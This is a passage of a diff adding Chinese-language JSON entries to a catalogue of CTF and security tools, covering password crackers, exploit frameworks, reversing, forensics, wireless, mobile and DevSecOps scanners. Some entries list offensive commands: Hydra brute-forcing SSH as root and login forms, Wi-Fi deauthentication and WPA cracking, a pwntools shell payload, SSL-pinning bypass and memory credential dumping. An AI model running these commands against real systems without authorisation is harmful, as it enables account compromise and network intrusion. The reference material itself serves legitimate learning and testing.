+          "title": "从 SSH 私钥提取哈希",
+          "command": "ssh2john id_rsa > key.hash"
+        },
+        {
+          "title": "增量（暴力）破解模式",
+          "command": "john --incremental hashes.txt"
+        }
+      ],
+      "interfacing": "`*2john` 工具族（`zip2john`、`pdf2john`、`ssh2john`、`keepass2john` 等）能把受密码保护的文件转换为 John 或 hashcat 可识别的哈希。若自动识别存在歧义，可用 `--format` 明确指定格式。在无 GPU 环境下非常实用；即便最终交给 hashcat 加速破解，也常借助它的文件格式提取工具预处理。",
+      "docs": [
+        {
+          "name": "John the Ripper 官方文档",
+          "url": "https://www.openwall.com/john/doc/"
+        }
+      ]
+    },
+    {
+      "id": "hydra",
+      "name": "Hydra",
+      "url": "https://github.com/vanhauser-thc/thc-hydra",
+      "icon": "lucide:key",
+      "category": "password",
+      "summary": "一款高速在线（网络）登录爆破工具，支持 SSH、FTP、HTTP 表单、RDP、SMB 等多种协议，用于对在线服务开展凭据爆破测试。",
+      "install": "Arch：`sudo pacman -S hydra`。Kali/Debian：`sudo apt install hydra`。",
+      "basics": [
+        {
+          "title": "SSH 登录爆破",
+          "command": "hydra -l root -P rockyou.txt ssh://<target>"
+        },
+        {
+          "title": "基于用户名字典爆破 FTP",
+          "command": "hydra -L users.txt -P pass.txt ftp://<target>"
+        },
+        {
+          "title": "HTTP POST 登录表单爆破",
+          "command": "hydra -l admin -P rockyou.txt <target> http-post-form '/login:user=^USER^&pass=^PASS^:F=Invalid'"
+        },
+        {
+          "title": "HTTP Basic 认证爆破",
+          "command": "hydra -L users.txt -P pass.txt <target> http-get /admin"
+        },
+        {
+          "title": "限制并发线程数",
+          "command": "hydra -t 4 -l user -P pass.txt ssh://<target>"
+        }
+      ],
+      "interfacing": "使用 `http-post-form` 模块时，必须提供登录路径、带 `^USER^`/`^PASS^` 占位符的请求体，以及登录失败（`F=`）或成功（`S=`）的匹配特征串。面对限流或易触发锁定的目标服务，务必调低 `-t` 并发线程数。仅适用于在线爆破——针对已获取的离线哈希，请使用 hashcat 或 John。",
+      "docs": [
+        {
+          "name": "Hydra 官方说明文档（README）",
+          "url": "https://github.com/vanhauser-thc/thc-hydra"
+        }
+      ]
+    },
+    {
+      "id": "cyberchef",
+      "name": "CyberChef",
+      "url": "https://gchq.github.io/CyberChef/",
+      "icon": "lucide:chef-hat",
+      "category": "crypto",
+      "summary": "基于浏览器的「网络瑞士军刀」级数据转换利器：可将 Base64、XOR、十六进制、加解密、哈希、压缩、正则等操作串联为可视化处理流程（Recipe）。全程纯客户端本地运行，支持完全离线使用。",
+      "install": "可直接访问在线托管版 `gchq.github.io/CyberChef`，或从 GitHub 仓库下载发行版压缩包在本地离线运行。",
+      "basics": [
+        {
+          "title": "Base64 解码",
+          "command": "# drag 'From Base64' into the recipe"
+        },
+        {
+          "title": "XOR 单字节爆破",
+          "command": "# 'XOR Brute Force' to recover a single-byte key"
+        },
+        {
+          "title": "Magic 自动识别编码",
+          "command": "# the 'Magic' operation guesses likely encodings"
+        },
+        {
+          "title": "多步骤串联解码",
+          "command": "# e.g. From Hex -> Gunzip -> From Base64 in one recipe"
+        }
+      ],
+      "interfacing": "整套处理流程（Recipe）可编码为 URL 保存或分享，且全部运算均在本地离线完成。不确定编码格式时先用「Magic」操作自动探测，再手动微调流程。非常适合在 CTF 取证与密码学题目初期快速研判，理清思路后再编写最终解题脚本。",
+      "docs": [
+        {
+          "name": "CyberChef 官方 Wiki",
+          "url": "https://github.com/gchq/CyberChef/wiki"
+        }
+      ]
+    },
+    {
+      "id": "pwntools",
+      "name": "pwntools",
+      "url": "https://github.com/Gallopsled/pwntools",
+      "icon": "si:python",
+      "category": "binary",
+      "summary": "CTF 与二进制漏洞利用开发的事实标准 Python 框架，集本地进程与远程 I/O 交互、字节打包、ELF/ROP 构造、Shellcode 生成及格式化字符串利用等能力于一体。",
+      "install": "执行 `pipx install pwntools`（或 `pip install pwntools`）。Arch 用户可直接从官方仓库安装 `python-pwntools`。",
+      "basics": [
+        {
+          "title": "引入模板",
+          "command": "from pwn import *"
+        },
+        {
+          "title": "连接本地进程或远程目标",
+          "command": "io = process('./chall')  # or: io = remote('host', 1337)"
+        },
+        {
+          "title": "配置目标上下文环境",
+          "command": "context.binary = './chall'  # sets arch/bits/endianness"
+        },
+        {
+          "title": "打包内存地址构造 Payload",
+          "command": "payload = flat(b'A'*40, p64(0xdeadbeef))"
+        },
+        {
+          "title": "发送 Payload 并接管交互式 Shell",
+          "command": "io.sendline(payload); io.interactive()"
+        },
+        {
+          "title": "自动构造 ROP 链",
+          "command": "rop = ROP(context.binary); rop.call('system', [next(elf.search(b'/bin/sh'))])"
+        }
+      ],
+      "interfacing": "只需将 `process()` 切换为 `remote()`，同一套 EXP 脚本即可在本地调试与远程打靶之间无缝切换。支持通过 `gdb.attach(io)` 联动 GDB 动态调试；内置的 `ELF`、`ROP`、`shellcraft` 模块可大幅自动化偏移计算与 gadget 拼接。是 pwnable.tw、pwn.college 等平台题目的标配利用脚手架。",
+      "docs": [
+        {
+          "name": "pwntools 官方文档",
+          "url": "https://docs.pwntools.com/"
+        }
+      ]
+    },
+    {
+      "id": "gdb-pwndbg",
+      "name": "GDB + pwndbg / GEF",
+      "url": "https://github.com/pwndbg/pwndbg",
+      "icon": "lucide:bug-play",
+      "category": "binary",
+      "summary": "搭配漏洞利用增强插件（pwndbg 或 GEF）的 GDB 调试环境，提供寄存器与栈上下文全景视图、堆结构分析、偏移定位及 ROP 辅助等功能，是 Pwn 动态分析的核心标配。",
+      "install": "Arch：`sudo pacman -S gdb pwndbg`（若用 GEF：`sudo pacman -S gef`）；也可从对应 GitHub 仓库手动安装，并在 `~/.gdbinit` 中配置加载。",
+      "basics": [
+        {
+          "title": "加载并调试二进制程序",
+          "command": "gdb ./chall"
+        },
+        {
+          "title": "重定向标准输入运行程序",
+          "command": "run < input.txt"
+        },
+        {
+          "title": "定位 EIP/RIP 溢出偏移（pwndbg）",
+          "command": "cyclic 200   # then: cyclic -l <value>"
+        },
+        {
+          "title": "查看栈或内存数据",
+          "command": "x/40gx $rsp"
+        },
+        {
+          "title": "检查堆布局与 Bin 状态（pwndbg）",
+          "command": "heap  # and: bins"
+        },
+        {
+          "title": "附加调试运行中的进程",
+          "command": "gdb -p <pid>"
+        }
+      ],
+      "interfacing": "pwndbg/GEF 会在每次断下时自动刷新寄存器、栈空间、反汇编及调用栈回溯视图。`cyclic`/`pattern` 用于快速求取溢出偏移，内置的 `rop`/`ropper` 集成可直接检索 gadget。在 pwntools 中调用 `gdb.attach(io, 'b *main')` 可实现脚本联调；做堆利用时务必匹配题目环境的 libc 版本，以确保堆行为完全一致。",
+      "docs": [
+        {
+          "name": "pwndbg 官方文档",
+          "url": "https://pwndbg.re/pwndbg/latest/"
+        }
+      ]
+    },
+    {
+      "id": "ropgadget",
+      "name": "ROPgadget",
+      "url": "https://github.com/JonathanSalwan/ROPgadget",
+      "icon": "lucide:binary",
+      "category": "binary",
+      "summary": "用于扫描二进制文件中的 ROP/JOP gadget，并支持自动拼接基础 ROP 链，是通过复用已有代码片段绕过 NX（数据执行保护）的常用工具。",
+      "install": "Arch：`sudo pacman -S rop-gadget`（或包名 `ropgadget`）；也可通过 `pipx install ropgadget` 安装。（同类替代工具：`ropper`。）",
+      "basics": [
+        {
+          "title": "列出全部可用 gadget",
+          "command": "ROPgadget --binary ./chall"
+        },
+        {
+          "title": "按指令筛选特定 gadget",
+          "command": "ROPgadget --binary ./chall --only 'pop|ret'"
+        },
+        {
+          "title": "搜索目标字符串地址",
+          "command": "ROPgadget --binary ./chall --string '/bin/sh'"
+        },
+        {
+          "title": "自动生成 ROP 链",
+          "command": "ROPgadget --binary ./chall --ropchain"
+        }
+      ],
+      "interfacing": "可将检索出的 gadget 地址写入 pwntools EXP，或直接交由 pwntools 的 `ROP()` 类解析目标二进制。善用 `--only` 参数精准过滤所需的 `pop`/`ret` 片段。动手构造 ROP 前，建议先用 `checksec` 确认 NX 与 PIE 防护状态。",
+      "docs": [
+        {
+          "name": "ROPgadget 官方说明文档（README）",
+          "url": "https://github.com/JonathanSalwan/ROPgadget"
+        }
+      ]
+    },
+    {
+      "id": "checksec",
+      "name": "checksec",
+      "url": "https://github.com/slimm609/checksec.sh",
+      "icon": "lucide:shield-check",
+      "category": "binary",
+      "summary": "快速检测二进制文件或进程编译时启用的漏洞缓解机制（NX、Stack Canary、PIE、RELRO、FORTIFY 等），帮助你第一时间判断可行的利用路径。",
+      "install": "Arch：`sudo pacman -S checksec`。Kali/Debian：`sudo apt install checksec`。（pwntools 在设置 `context.binary` 时也会自动内置调用 `checksec`。）",
+      "basics": [
+        {
+          "title": "检测二进制文件防护",
+          "command": "checksec --file=./chall"
+        },
+        {
+          "title": "检测指定运行中进程",
+          "command": "checksec --pid=<pid>"
+        },
+        {
+          "title": "检测所有进程及加载库",
+          "command": "checksec --proc-all"
+        }
+      ],
+      "interfacing": "拿到任何 Pwn 目标后的第一步必跑工具：无 Canary 意味着可直接栈溢出覆写返回地址；开启 PIE 则需先泄露出基址；Partial RELRO 说明 GOT 表仍可写。检测结果将直接决定采用 ret2win、ret2libc、ROP 还是 GOT 表覆写等利用方案。",
+      "docs": [
+        {
+          "name": "checksec 官方说明文档（README）",
+          "url": "https://github.com/slimm609/checksec.sh"
+        }
+      ]
+    },
+    {
+      "id": "ghidra",
+      "name": "Ghidra",
+      "url": "https://ghidra-sre.org",
+      "icon": "lucide:binary",
+      "category": "reversing",
+      "summary": "由美国国家安全局（NSA）开源的免费软件逆向工程套件，内置强大的多架构反编译器，支持交叉引用分析、自动化脚本扩展及多人协作项目。",
+      "install": "Arch：`sudo pacman -S ghidra`。其他平台可从 `ghidra-sre.org` 下载发行版压缩包（需预先安装 JDK）。",
+      "basics": [
+        {
+          "title": "新建项目并导入样本",
+          "command": "# File > New Project, then import the binary and run auto-analysis"
+        },
+        {
+          "title": "反编译目标函数",
+          "command": "# double-click a function; the Decompiler pane shows C-like pseudocode"
+        },
+        {
+          "title": "追踪交叉引用（xrefs）",
+          "command": "# right-click a symbol > References to find callers/uses"
+        },
+        {
+          "title": "重命名与修正变量类型",
+          "command": "# L to rename, Ctrl+L to set a variable's type"
+        },
+        {
+          "title": "编写自动化分析脚本",
+          "command": "# Window > Script Manager for Java/Python (Ghidrathon) automation"
+        }
+      ],
+      "interfacing": "其反编译器是 CTF 逆向与恶意软件初筛的主力引擎。借助 `analyzeHeadless` 无头模式可实现批量分析或接入 CI 流水线；通过 Ghidra 脚本（原生支持 Java，或借 Ghidrathon 使用 Python）可自动化完成批量重命名、去混淆与关键数据提取，是 IDA Pro 的优质免费替代方案。",
+      "docs": [
+        {
+          "name": "Ghidra 快捷键与文档速查",
+          "url": "https://ghidra-sre.org/CheatSheet.html"
+        }
+      ]
+    },
+    {
+      "id": "radare2",
+      "name": "radare2 / rizin",
+      "url": "https://rizin.re",
+      "icon": "lucide:binary",
+      "category": "reversing",
+      "summary": "一款高度可脚本化的命令行逆向工程框架，集反汇编、动态调试、二进制补丁修改与静态分析于一身。Rizin 是其注重易用性的衍生分支（配套提供 Cutter 图形界面）。",
+      "install": "Arch：`sudo pacman -S radare2`（及/或 `rizin`）；也可通过官方安装脚本部署。",
+      "basics": [
+        {
+          "title": "打开文件并执行自动分析",
+          "command": "r2 -A ./chall"
+        },
+        {
+          "title": "列出所有识别到的函数",
+          "command": "afl"
+        },
+        {
+          "title": "反汇编指定函数",
+          "command": "pdf @ main"
+        },
+        {
+          "title": "跳转到指定符号地址",
+          "command": "s sym.main"
+        },
+        {
+          "title": "进入可视化控制流图模式",
+          "command": "VV  # press q to exit"
+        },
+        {
+          "title": "以调试模式启动程序",
+          "command": "r2 -d ./chall"
+        }
+      ],
+      "interfacing": "命令支持自由组合（如 `pdf @ main`）；可通过 `-i` 执行批处理脚本，亦可通过 `r2pipe` API 在 Python 等语言中远程驱动。Rizin 延续了相近的命令语法，并基于同款引擎提供 Qt 图形界面 Cutter，可作为类 Ghidra 替代方案。虽学习曲线较陡，但在快速分析与二进制打补丁时效率极高。",
+      "docs": [
+        {
+          "name": "radare2 官方指南（radare2 Book）",
+          "url": "https://book.rada.re/"
+        },
+        {
+          "name": "Rizin 官方文档",
+          "url": "https://rizin.re/learn/"
+        }
+      ]
+    },
+    {
+      "id": "binwalk",
+      "name": "binwalk",
+      "url": "https://github.com/ReFirmLabs/binwalk",
+      "icon": "lucide:file-scan",
+      "category": "forensics",
+      "summary": "通过对固件镜像或任意二进制数据块进行文件头特征扫描与数据雕刻，快速分析并提取其中内嵌的文件与文件系统。",
+      "install": "Arch：`sudo pacman -S binwalk`。Kali/Debian：`sudo apt install binwalk`。",
+      "basics": [
+        {
+          "title": "特征签名扫描",
+          "command": "binwalk firmware.bin"
+        },
+        {
+          "title": "提取识别出的全部内嵌文件",
+          "command": "binwalk -e firmware.bin"
+        },
+        {
+          "title": "递归深度提取",
+          "command": "binwalk -Me firmware.bin"
+        },
+        {
+          "title": "信息熵分布分析",
+          "command": "binwalk -E firmware.bin"
+        }
+      ],
+      "interfacing": "`-Me` 可递归提取层层嵌套的归档与文件系统（注意监控磁盘占用）；信息熵分析（`-E`）可用于定位加密或高压缩区域。针对 SquashFS、JFFS2、UBIFS 等固件格式，可搭配 `firmware-mod-kit`、`jefferson`、`ubi_reader` 协同处理。广泛用于硬件/IoT 安全与 CTF 取证题目，提取出的内容务必按不可信文件隔离对待。",
+      "docs": [
+        {
+          "name": "binwalk 官方说明文档（README）",
+          "url": "https://github.com/ReFirmLabs/binwalk"
+        }
+      ]
+    },
+    {
+      "id": "volatility3",
+      "name": "Volatility 3",
+      "url": "https://github.com/volatilityfoundation/volatility3",
+      "icon": "lucide:hard-drive",
+      "category": "forensics",
+      "summary": "业内领先的内存取证框架，可从内存镜像（RAM 转储）中提取进程列表、网络连接、注入代码、系统凭据及各类取证痕迹。Volatility 3 摒弃了旧版繁琐的 Profile 机制，改为自动解析符号表。",
+      "install": "Arch：`sudo pacman -S volatility3`（命令为 `vol`）；或执行 `pipx install volatility3` 安装。",
+      "basics": [
+        {
+          "title": "列出运行中的进程",
+          "command": "vol -f mem.raw windows.pslist"
+        },
+        {
+          "title": "扫描隐藏或已终止的进程",
+          "command": "vol -f mem.raw windows.psscan"
+        },
+        {
+          "title": "提取进程启动命令行",
+          "command": "vol -f mem.raw windows.cmdline"
+        },
+        {
+          "title": "排查网络连接记录",
+          "command": "vol -f mem.raw windows.netscan"
+        },
+        {
+          "title": "转储进程关联文件",
+          "command": "vol -f mem.raw -o out/ windows.dumpfiles --pid 1234"
+        },
+        {
+          "title": "调用 Linux 内存分析插件",
+          "command": "vol -f mem.lime linux.pslist"
+        }
+      ],
+      "interfacing": "插件按操作系统划分命名空间（`windows.*`、`linux.*`、`mac.*`）。Volatility 3 可自动拉取符号表；遇到冷门或定制内核时，可手动提供自定义 ISF JSON 符号文件。常先通过 `windows.hashdump` / `lsadump` 提取系统哈希凭据，再送入 hashcat 离线破解，是 CyberDefenders 等平台数字取证与应急响应（DFIR）题目的核心工具。",
+      "docs": [
+        {
+          "name": "Volatility 3 官方文档",
+          "url": "https://volatility3.readthedocs.io/"
+        }
+      ]
+    },
+    {
+      "id": "wireshark",
+      "name": "Wireshark / tshark",
+      "url": "https://www.wireshark.org",
+      "icon": "si:wireshark",
+      "category": "network",
+      "summary": "业界标准的网络协议分析器，用于捕获与深度解析网络流量；tshark 是其命令行版本，适合脚本自动化与无界面抓包，是 PCAP 流量分析的必备利器。",
+      "install": "Arch：`sudo pacman -S wireshark-qt`（GUI）/ `wireshark-cli`（tshark）。Kali/Debian：`sudo apt install wireshark tshark`。",
+      "basics": [
+        {
+          "title": "打开流量包（GUI）",
+          "command": "wireshark capture.pcap"
+        },
+        {
+          "title": "使用 tshark 读取并应用显示过滤器",
+          "command": "tshark -r capture.pcap -Y 'http.request'"
+        },
+        {
+          "title": "实时抓包并保存到文件",
+          "command": "tshark -i eth0 -w live.pcap"
+        },
+        {
+          "title": "提取指定协议字段",
+          "command": "tshark -r capture.pcap -T fields -e ip.src -e http.host"
+        },
+        {
+          "title": "追踪 TCP 流",
+          "command": "tshark -r capture.pcap -z follow,tcp,ascii,0 -q"
+        }
+      ],
+      "interfacing": "显示过滤器（-Y）与捕获/BPF 过滤器（-f）语法不同。使用“Follow TCP/HTTP Stream”可完整还原会话；通过“File > Export Objects”可导出传输的文件。tshark -T fields 便于将提取的字段数据接入脚本处理。将当前用户加入 wireshark 用户组后，即可在非 root 权限下抓包。",
+      "docs": [
+        {
+          "name": "Wireshark 用户指南",
+          "url": "https://www.wireshark.org/docs/wsug_html_chunked/"
+        },
+        {
+          "name": "显示过滤器参考手册",
+          "url": "https://www.wireshark.org/docs/dfref/"
+        }
+      ]
+    },
+    {
+      "id": "exiftool",
+      "name": "ExifTool",
+      "url": "https://exiftool.org",
+      "icon": "lucide:image",
+      "category": "forensics",
+      "summary": "用于读取、写入和编辑图片、文档及音视频文件的元数据——在 OSINT、电子取证与隐写术题目中，往往是排查文件元数据中隐藏信息的首选工具。",
+      "install": "Arch：`sudo pacman -S perl-image-exiftool`。Kali/Debian：`sudo apt install libimage-exiftool-perl`。",
+      "basics": [
+        {
+          "title": "导出全部元数据",
+          "command": "exiftool photo.jpg"
+        },
+        {
+          "title": "读取指定元数据标签",
+          "command": "exiftool -GPSLatitude -GPSLongitude photo.jpg"
+        },
+        {
+          "title": "递归扫描整个目录",
+          "command": "exiftool -r ./images/"
+        },
+        {
+          "title": "清除全部元数据",
+          "command": "exiftool -all= photo.jpg"
+        },
+        {
+          "title": "提取内嵌缩略图",
+          "command": "exiftool -b -ThumbnailImage photo.jpg > thumb.jpg"
+        }
+      ],
+      "interfacing": "GPS 标签可用于照片地理定位（OSINT）；注释、作者字段及内嵌缩略图中常藏有 Flag。若元数据提示文件末尾附加了数据，可配合 binwalk 或 steghide 进一步分析。支持对整个目录批量编辑元数据。",
+      "docs": [
+        {
+          "name": "ExifTool 官方文档",
+          "url": "https://exiftool.org/exiftool_pod.html"
+        }
+      ]
+    },
+    {
+      "id": "stego",
+      "name": "steghide / stegseek / zsteg",
+      "url": "https://github.com/RickdeJager/stegseek",
+      "icon": "lucide:scan-eye",
+      "category": "forensics",
+      "summary": "隐写术三剑客：steghide 用于在 JPEG/BMP/WAV 文件中嵌入与提取隐藏数据，stegseek 可极速爆破 steghide 密码短语，zsteg 专攻 PNG/BMP 中的 LSB 隐写检测。",
+      "install": "Arch：`yay -S steghide stegseek zsteg`（AUR）。Kali/Debian：`sudo apt install steghide`，并从 Release 页面下载安装 stegseek；zsteg 通过 `gem install zsteg` 安装。",
+      "basics": [
+        {
+          "title": "提取隐藏数据（已知密码）",
+          "command": "steghide extract -sf image.jpg"
+        },
+        {
+          "title": "嵌入隐藏数据",
+          "command": "steghide embed -cf cover.jpg -ef secret.txt"
+        },
+        {
+          "title": "爆破 steghide 密码",
+          "command": "stegseek image.jpg rockyou.txt"
+        },
+        {
+          "title": "扫描 PNG 中的 LSB 隐写数据",
+          "command": "zsteg image.png"
+        },
+        {
+          "title": "使用 zsteg 执行全量检测",
+          "command": "zsteg -a image.png"
+        }
+      ],
+      "interfacing": "stegseek 是爆破 steghide 密码的高效方案（也可通过 --seed 参数在无密码的情况下直接尝试提取）。zsteg 专注于 steghide 不支持的 PNG/BMP LSB 隐写手法。在动用专用隐写工具前，建议先运行 exiftool 与 binwalk 确认真实文件类型并排查尾部附加数据。",
+      "docs": [
+        {
+          "name": "stegseek 说明文档（README）",
+          "url": "https://github.com/RickdeJager/stegseek"
+        },
+        {
+          "name": "zsteg 说明文档（README）",
+          "url": "https://github.com/zed-0xff/zsteg"
+        }
+      ]
+    },
+    {
+      "id": "aircrack-ng",
+      "name": "Aircrack-ng",
+      "url": "https://www.aircrack-ng.org",
+      "icon": "lucide:wifi",
+      "category": "wireless",
+      "summary": "经典的 Wi-Fi 安全审计套件，涵盖监听模式抓包、解除认证（Deauth）攻击、握手包捕获以及 WEP/WPA-PSK 密钥破解。",
+      "install": "Arch：`sudo pacman -S aircrack-ng`。Kali/Debian：`sudo apt install aircrack-ng`。",
+      "basics": [
+        {
+          "title": "开启网卡监听模式",
+          "command": "sudo airmon-ng start wlan0"
+        },
+        {
+          "title": "扫描周边无线网络",
+          "command": "sudo airodump-ng wlan0mon"
+        },
+        {
+          "title": "捕获目标 AP 的握手包",
+          "command": "sudo airodump-ng -c <ch> --bssid <AP> -w cap wlan0mon"
+        },
+        {
+          "title": "发送 Deauth 帧强制触发重连握手",
+          "command": "sudo aireplay-ng --deauth 5 -a <AP> -c <client> wlan0mon"
+        },
+        {
+          "title": "破解 WPA 握手包",
+          "command": "aircrack-ng -w rockyou.txt cap-01.cap"
+        }
+      ],
+      "interfacing": "需要支持监听模式与帧注入的无线网卡。捕获四次握手包后（airodump 界面出现“WPA handshake”即表示成功），既可用 aircrack-ng 离线破解，也可转换为 Hashcat 22000 模式以借助 GPU 加速。请仅对已获授权的网络开展测试。",
+      "docs": [
+        {
+          "name": "Aircrack-ng 官方文档",
+          "url": "https://www.aircrack-ng.org/documentation.html"
+        }
+      ]
+    },
+    {
+      "id": "frida",
+      "name": "Frida / Objection",
+      "url": "https://frida.re",
+      "icon": "lucide:smartphone",
+      "category": "mobile",
+      "summary": "跨平台动态插桩工具集，可在运行时 Hook 并修改 Android、iOS 及桌面端应用；Objection 基于 Frida 封装，提供开箱即用的移动端运行时测试能力（如绕过 SSL Pinning、枚举类与方法等）。",
+      "install": "通过 `pipx install frida-tools objection` 安装。需将版本一致的 frida-server 推送至已 Root 的 Android 设备或模拟器；Arch Linux 也可直接安装 `frida`/`frida-tools` 软件包。",
+      "basics": [
+        {
+          "title": "列出目标设备上的进程",
+          "command": "frida-ps -U"
+        },
+        {
+          "title": "注入脚本进行 Hook",
+          "command": "frida -U -n <app> -l hook.js"
+        },
+        {
+          "title": "追踪目标方法调用",
+          "command": "frida-trace -U -n <app> -i 'open*'"
+        },
+        {
+          "title": "Objection：启动交互式应用探索",
+          "command": "objection -g <package> explore"
+        },
+        {
+          "title": "Objection：禁用 SSL Pinning 证书校验",
+          "command": "android sslpinning disable"
+        }
+      ],
+      "interfacing": "frida-server 与本机客户端版本必须严格匹配；-U 参数用于连接 USB 设备。Objection 的交互式终端（REPL）内置了常见 Frida Hook 能力（SSL Pinning 绕过、Root 检测绕过、类与方法枚举）。绕过证书绑定后，即可配合 Burp Suite 等代理抓取并分析应用流量。",
+      "docs": [
+        {
+          "name": "Frida 官方文档",
+          "url": "https://frida.re/docs/home/"
+        },
+        {
+          "name": "Objection Wiki 手册",
+          "url": "https://github.com/sensepost/objection/wiki"
+        }
+      ]
+    },
+    {
+      "id": "jadx-apktool",
+      "name": "jadx / apktool",
+      "url": "https://github.com/skylot/jadx",
+      "icon": "si:android",
+      "category": "mobile",
+      "summary": "Android 静态分析双璧：jadx 可将 APK/DEX 反编译为易读的 Java 代码；apktool 用于反汇编资源文件与 smali 代码，并支持修改后的重新打包与重签名。",
+      "install": "Arch：`sudo pacman -S jadx` 与 `yay -S android-apktool`（AUR）。Kali/Debian：`sudo apt install jadx apktool`。",
+      "basics": [
+        {
+          "title": "反编译为 Java 代码（GUI）",
+          "command": "jadx-gui app.apk"
+        },
+        {
+          "title": "命令行反编译至指定目录",
+          "command": "jadx -d out/ app.apk"
+        },
+        {
+          "title": "解包 APK（提取 smali 与资源文件）",
+          "command": "apktool d app.apk -o app_src"
+        },
+        {
+          "title": "修改后重新打包 APK",
+          "command": "apktool b app_src -o patched.apk"
+        },
+        {
+          "title": "对重打包的 APK 重新签名",
+          "command": "apksigner sign --ks my.keystore patched.apk"
+        }
+      ],
+      "interfacing": "jadx 适合快速审计业务逻辑、排查硬编码密钥与接口端点；apktool 适合修改 smali 或资源文件后重打包。执行 apktool b 后需先完成 zipalign 对齐与 apksigner 签名方可安装。可使用 `adb shell pm path <pkg>` 定位应用路径再通过 `adb pull` 导出 APK，并与 Frida 配合开展动静结合分析。",
+      "docs": [
+        {
+          "name": "jadx 说明文档（README）",
+          "url": "https://github.com/skylot/jadx"
+        },
+        {
+          "name": "apktool 官方文档",
+          "url": "https://apktool.org/docs/"
+        }
+      ]
+    },
+    {
+      "id": "mobsf",
+      "name": "MobSF",
+      "url": "https://github.com/MobSF/Mobile-Security-Framework-MobSF",
+      "icon": "lucide:smartphone",
+      "category": "mobile",
+      "summary": "移动安全框架（Mobile Security Framework），面向 Android/iOS 应用的一体化自动动静态分析平台：上传 APK/IPA 即可生成详尽的安全评估报告，涵盖权限配置、硬编码敏感信息、不安全 API 与第三方追踪器等。",
+      "install": "最简便的方式是通过 Docker 启动：`docker run -it --rm -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest`，随后在浏览器访问 http://localhost:8000。",
+      "basics": [
+        {
+          "title": "通过 Docker 运行",
+          "command": "docker run -it --rm -p 8000:8000 opensecurity/mobile-security-framework-mobsf:latest"
+        },
+        {
+          "title": "分析移动应用",
+          "command": "# upload the APK/IPA in the web UI; static analysis runs automatically"
+        },
+        {
+          "title": "动态分析",
+          "command": "# connect an Android VM/emulator for the dynamic analyzer"
+        },
+        {
+          "title": "通过 REST API 实现自动化扫描",
+          "command": "curl -F 'file=@app.apk' http://localhost:8000/api/v1/upload -H 'Authorization: <API_KEY>'"
+        }
+      ],
+      "interfacing": "静态分析仅需上传安装包即可完成，动态分析则需接入 Android 虚拟机或模拟器。其 REST API（上传、扫描、导出报告）可无缝集成至 CI 流水线。建议将 MobSF 报告作为初筛线索图谱，再借助 jadx 与 Frida 进行人工深度挖掘。",
+      "docs": [
+        {
+          "name": "MobSF 官方文档",
+          "url": "https://mobsf.github.io/docs/"
+        }
+      ]
+    },
+    {
+      "id": "trivy",
+      "name": "Trivy",
+      "url": "https://github.com/aquasecurity/trivy",
+      "icon": "si:trivy",
+      "category": "devsecops",
+      "summary": "高速一站式安全扫描器，覆盖容器镜像、文件系统、Git 仓库与基础设施即代码（IaC），可精准检出存在漏洞的依赖包、配置缺陷及敏感凭证泄露。",
+      "install": "Arch：`sudo pacman -S trivy`，或使用 Aqua Security 官方安装脚本。",
+      "basics": [
+        {
+          "title": "扫描容器镜像",
+          "command": "trivy image nginx:latest"
+        },
+        {
+          "title": "扫描本地文件系统",
+          "command": "trivy fs ."
+        },
+        {
+          "title": "扫描 IaC 与配置文件",
+          "command": "trivy config ./terraform"
+        },
+        {
+          "title": "在 CI 中按风险等级触发阻断",
+          "command": "trivy image --exit-code 1 --severity CRITICAL,HIGH <image>"
+        },
+        {
+          "title": "扫描远程代码仓库",
+          "command": "trivy repo https://github.com/org/repo"
+        }
+      ],
+      "interfacing": "支持通过 --format json/sarif/cyclonedx 输出结果，便于对接 CI 看板与 SBOM 工具链；配合 --exit-code 可实现流水线质量门禁。单二进制文件即涵盖漏洞、错误配置、敏感信息与开源许可证扫描，可与 Semgrep（代码审计）及 gitleaks（提交历史扫描）协同构筑纵深 DevSecOps 防线。",
+      "docs": [
+        {
+          "name": "Trivy 官方文档",
+          "url": "https://trivy.dev/latest/docs/"
+        }
+      ]
+    },
+    {
+      "id": "semgrep",
+      "name": "Semgrep",
+      "url": "https://semgrep.dev",
+      "icon": "lucide:code",
+      "category": "devsecops",
+      "summary": "高速多语言静态应用安全测试（SAST）工具，通过简洁易读的 YAML 规则匹配代码模式，擅长定位常见漏洞特征并在团队内推行安全编码规范。",
+      "install": "通过 `pipx install semgrep` 安装；Arch 用户可用 `yay -S semgrep-bin`（AUR），亦支持通过 Docker 运行。",
+      "basics": [
+        {
+          "title": "使用默认规则集扫描",
+          "command": "semgrep scan --config auto ."
+        },
+        {
+          "title": "指定特定规则集扫描",
+          "command": "semgrep scan --config p/owasp-top-ten ."
+        },
+        {
+          "title": "运行自定义规则",
+          "command": "semgrep scan --config my-rules.yml ."
+        },
+        {
+          "title": "输出 SARIF 报告接入 CI",
+          "command": "semgrep scan --config auto --sarif -o out.sarif ."
+        },
+        {
+          "title": "检出问题时触发 CI 阻断",
+          "command": "semgrep ci"
+        }
+      ],
+      "interfacing": "规则采用基于模式匹配的 YAML 语法（semgrep.dev/registry 收录了数千条现成规则），也可自行编写规则沉淀项目专属漏洞模式。SARIF/JSON 格式可直接集成至 GitHub Code Scanning；`semgrep ci` 针对流水线做了专门优化，支持增量变更（Diff-aware）扫描。",
+      "docs": [
+        {
+          "name": "Semgrep 官方文档",
+          "url": "https://semgrep.dev/docs/"
+        }
+      ]
+    },
+    {
+      "id": "secrets-scanners",
+      "name": "gitleaks / TruffleHog",
+      "url": "https://github.com/gitleaks/gitleaks",
+      "icon": "lucide:key",
+      "category": "devsecops",
+      "summary": "敏感凭证扫描工具，用于检出源码与 Git 提交历史中的硬编码凭据和 API 密钥；TruffleHog 还能进一步自动验证检出的密钥是否仍处于有效状态。",
+      "install": "gitleaks：Arch 下执行 `sudo pacman -S gitleaks`。TruffleHog：通过 `yay -S trufflehog`（AUR）或官方安装脚本安装。",
+      "basics": [
+        {
+          "title": "gitleaks 扫描仓库（含完整提交历史）",
+          "command": "gitleaks detect --source . -v"
+        },
+        {
+          "title": "gitleaks 仅扫描当前工作目录",
+          "command": "gitleaks detect --no-git"
+        },
+        {
+          "title": "TruffleHog 扫描 Git 仓库并验证密钥有效性",
+          "command": "trufflehog git file://. --only-verified"
+        },
+        {
+          "title": "TruffleHog 扫描指定 GitHub 组织",
+          "command": "trufflehog github --org=<org> --only-verified"
+        },
+        {
+          "title": "TruffleHog 扫描 S3 存储桶",
+          "command": "trufflehog s3 --bucket=<name>"
+        }
+      ],
